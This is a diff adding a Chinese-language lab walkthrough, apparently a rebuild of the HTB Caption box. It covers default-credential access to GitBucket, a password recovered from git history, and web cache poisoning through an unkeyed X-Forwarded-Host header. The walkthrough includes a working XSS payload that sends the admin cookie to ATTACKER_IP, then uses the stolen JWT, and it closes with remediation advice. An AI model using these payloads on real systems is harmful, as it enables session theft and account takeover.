@@ -16,6 +16,79 @@
 
 原题公开资料没有提供完整的 Caption Portal Flask 源码。Portal 业务路由和普通数据由本 Lab 根据公开 Writeup 重建；GitBucket、HAProxy、Varnish、Copyparty、Apache Thrift 使用真实上游组件。目标内的 Playwright 管理员浏览器是为了让原题中管理员访问被污染页面的行为在单容器环境内稳定复现而加入的 TTP 机制。
 
+## Web 阶段：GitBucket 历史凭据与共享缓存投毒
+
+### 1. 使用 GitBucket 默认凭据访问私有仓库
+
+访问 GitBucket：
+
+    http://caption.ttp:8080/
+
+原题发布时的 GitBucket 使用默认管理员凭据 `root:root`，并且两个仓库不是公开仓库。这个初始状态与后来 HTB 修补后的状态不同：修补后仓库被设为公开，默认凭据也被移除。本 Lab 复现原题发布时的入口。
+
+克隆 Caption-Portal：
+
+    git clone http://root:root@caption.ttp:8080/git/root/Caption-Portal.git
+    cd Caption-Portal
+    git log --oneline --all
+
+查看初始提交中的 HAProxy 配置：
+
+    git show <initial-commit>:config/haproxy/haproxy.cfg
+
+初始提交中的 HAProxy 用户列表保存了 Margo 的门户认证口令。后续的 `Update access control` 提交删除了这项配置，因此只查看最新版本会错过凭据。
+
+使用初始提交中恢复的口令登录门户：
+
+    Username: margo
+    Password: <从初始提交恢复的口令>
+
+Margo 是普通运维账户。登录后可以查看防火墙、路由器和服务台页面，但没有 Supervisor 权限。页面由 Flask 应用和 SQLite 数据库实际提供，不是静态 HTML 演示。
+
+### 2. 识别 Varnish 缓存与未参与缓存键的请求头
+
+查看门户中的 Firewalls 页面：
+
+    http://caption.ttp/firewalls
+
+响应会经过 Varnish。该页面的响应可缓存约 120 秒，而 Varnish 默认缓存键使用请求 Host 和 URL，不会自动把 `X-Forwarded-Host` 纳入缓存键。
+
+Firewalls 页面会把 `X-Forwarded-Host` 的值插入脚本标签的 `src` 属性。模板没有对这个值进行 HTML 属性上下文编码。攻击者因此可以改变页面的 HTML 结构，而缓存层又会把这份响应交给之后访问同一 URL 的其他用户。
+
+先在攻击机启动 HTTP 回调接收端：
+
+    python3 -m http.server 8000
+
+等待旧缓存对象失效，或调用目标的缓存清理方法：
+
+    curl -i -X XCGFULLBAN http://caption.ttp/
+
+使用 Margo 的 session Cookie 请求完全相同的 `/firewalls` URL，并注入能够关闭原脚本标签、触发图片错误事件、再补上脚本标签的内容：
+
+    curl -i \
+      -b 'session=<MARGO_JWT>' \
+      -H "X-Forwarded-Host: xss\"></script><img src=x onerror=\"location='http://ATTACKER_IP:8000/?session='+document.cookie\"><script src=\"" \
+      http://caption.ttp/firewalls
+
+检查响应中是否出现注入内容，以及响应头是否显示缓存 MISS。随后管理员浏览器会以 Supervisor 身份登录，并周期性访问同一个 `/firewalls` URL。由于缓存键不包含 `X-Forwarded-Host`，管理员拿到的是攻击者写入的缓存对象。
+
+脚本事件会把管理员浏览器中的 `session` Cookie 发送到攻击机。该 Cookie 没有设置 HttpOnly，因此可被页面脚本读取。等待攻击机 HTTP 服务记录管理员的请求，提取其中的完整 JWT。
+
+### 3. 使用管理员 JWT 读取审计记录
+
+门户将 Web checkpoint 放在 Supervisor 的网络审计记录中。使用管理员 JWT 访问：
+
+    curl -i -H 'Cookie: session=<ADMIN_JWT>' \
+      http://caption.ttp/admin/audit
+
+在 `network-review` 审计记录中取得 Web 阶段 Flag。这个审计记录是 TTP 增加的教学 checkpoint，不是原题的 Flag。
+
+### 漏洞根因与修复
+
+成立条件包括：请求头能影响后端响应、该请求头没有参与缓存键、响应会被共享缓存，以及更高权限用户会请求同一个缓存对象。缺少其中任一条件，跨用户影响都可能不成立。
+
+不要把未受信任的转发请求头直接拼入 HTML。应由可信代理覆盖客户端传入的转发头，并在输出时按 HTML 属性上下文正确编码。对于缓存，应明确声明哪些请求头会改变响应，并将其纳入缓存键，或对个性化响应禁用共享缓存。会话 Cookie 还应设置 HttpOnly，降低脚本读取会话凭据的能力。
+
 ## Proxy 阶段：H2C Upgrade 隧道绕过 HAProxy ACL
 
 ### 1. 验证普通 HTTP 访问被拒绝
